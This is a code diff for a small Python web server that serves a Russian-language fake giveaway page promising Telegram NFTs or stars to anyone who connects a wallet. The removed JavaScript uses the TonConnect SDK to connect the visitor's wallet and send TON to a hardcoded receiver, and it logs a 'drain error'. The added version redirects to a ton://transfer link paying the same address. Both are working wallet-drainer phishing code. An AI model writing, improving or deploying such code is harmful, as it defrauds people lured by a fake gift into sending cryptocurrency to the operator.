@@ -5,34 +5,7 @@ BASE = os.path.dirname(os.path.abspath(__file__))
 MANIFEST_PATH = os.path.join(BASE, "tonconnect-manifest.json")
 
 TON_RECEIVER = "UQCipNYFfHwLjAVptptBTsCfeo1JLFqFpz1u620d2f3-b0ro"
-
-INJECT = """
-(function () {
-  const TON_RECEIVER = "%s";
-  window.claimNow = function () {
-    const s = document.createElement("script");
-    s.src = "https://unpkg.com/@tonconnect/sdk@0.0.34/dist/tonconnect-sdk.min.js";
-    s.onload = async function () {
-      try {
-        const connector = new window.TonConnect({
-          manifestUrl: location.origin + "/tonconnect-manifest.json"
-        });
-        const wallets = await connector.getWallets();
-        await connector.connect(wallets[0]);
-        const tx = {
-          validUntil: Math.floor(Date.now() / 1000) + 300,
-          messages: [{ address: TON_RECEIVER, amount: "10000000" }]
-        };
-        await connector.sendTransaction(tx);
-      } catch (e) {
-        console.log("drain error", e);
-        alert("Ошибка подключения: " + e.message);
-      }
-    };
-    document.head.appendChild(s);
-  };
-})();
-""" % TON_RECEIVER
+AMOUNT_NANO = "10000000"  # 0.01 TON
 
 PAGE = """<!doctype html>
 <html lang="ru">
@@ -52,9 +25,17 @@ PAGE = """<!doctype html>
 <div class="box">
   <h1>🎁 Ваш подарок готов</h1>
   <p>Подключите свой кошелек, чтобы получить Telegram NFT / звезды.</p>
-  <button onclick="window.claimNow()">Заявить права сейчас</button>
+  <button onclick="go()">Заявить права сейчас</button>
 </div>
-<script>__INJECT__</script>
+<script>
+function go() {
+  const to = "__TON_RECEIVER__";
+  const amt = "__AMOUNT__";
+  const body = encodeURIComponent("Claim");
+  const url = "ton://transfer/" + to + "?amount=" + amt + "&text=" + body;
+  window.location.href = url;
+}
+</script>
 </body>
 </html>
 """
@@ -77,7 +58,7 @@ class Handler(BaseHTTPRequestHandler):
             if os.path.isfile(MANIFEST_PATH):
                 return self._send(200, open(MANIFEST_PATH, "rb").read(), "application/json")
             return self._send(404, b"{}", "application/json")
-        html = PAGE.replace("__INJECT__", INJECT).encode("utf-8")
+        html = PAGE.replace("__TON_RECEIVER__", TON_RECEIVER).replace("__AMOUNT__", AMOUNT_NANO).encode("utf-8")
         self._send(200, html)
 
     def log_message(self, *args):
